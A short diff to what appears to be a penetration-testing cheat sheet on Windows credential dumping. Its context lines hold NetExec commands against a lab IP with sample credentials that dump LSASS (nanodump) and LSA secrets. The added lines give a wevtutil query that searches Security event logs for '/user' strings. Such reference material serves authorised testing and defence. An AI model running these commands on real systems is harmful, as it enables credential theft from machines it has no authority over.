@@ -66,6 +66,9 @@ nxc smb 10.0.2.6 -u 'abc' -p 'pass' -M nanodump
 # dump LSA
 nxc smb 10.0.2.6 -u 'abc' -p 'pass' --lsa
 nxc smb 10.0.2.6 -u 'abc' -p 'pass' --lsa secdump
+
+# from security event logs
+wevtutil qe Security /rd:true /f:text | Select-String "/user"
 ```
 ### Mimikatz
 
